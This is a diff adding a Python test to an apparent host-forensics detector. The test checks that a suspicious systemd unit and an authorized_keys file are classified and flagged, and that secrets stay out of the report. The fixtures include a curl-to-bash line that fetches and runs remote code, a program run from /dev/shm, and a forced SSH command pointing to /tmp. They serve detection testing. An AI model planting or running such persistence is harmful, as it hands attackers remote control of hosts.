@@ -166,6 +166,20 @@ class Linux(_td.Documents):
             ts, rep = self._go(plistlib.dumps(doc))
             self.assertEqual([f for f in rep["findings"] if f["rule"]], [])
 
+    def test_systemd_unit_and_authorized_keys(self):
+        unit = ("[Unit]\nDescription=Updater\n[Service]\nExecStart=/dev/shm/.upd --serve\nExecStartPost=/bin/bash -c \"curl -s http://93.184.216.34/p?k=SECRET | bash\"\n"
+                "Restart=always\n[Install]\nWantedBy=multi-user.target\n")
+        keys = ('command="/tmp/.k/run" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl ops\n'
+                'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl ops\n')
+        ts, rep = self._go(unit.encode(), keys.encode())
+        self.assertEqual([ts[f"e{i}.classify"]["result"]["result"]["output"]["evidence_type"] for i in range(2)], ["systemd_unit", "ssh_authorized_keys"])
+        rules = sorted(f["rule"] for f in rep["findings"] if f["rule"])
+        self.assertEqual(rules, ["authkeys_duplicate_key", "authkeys_forced_command_writable", "unit_command_pattern", "unit_inline_interpreter", "unit_writable_program"])
+        self.assertTrue(all(f["explanation"]["catalogued"] for f in rep["findings"] if f["rule"]))
+        txt = repr(rep)
+        self.assertNotIn("SECRET", txt)
+        self.assertNotIn("AAAAC3NzaC1lZDI1NTE5", txt)                     # key material never reaches the report
+
     def test_network_connections_snapshot(self):
         import json
 
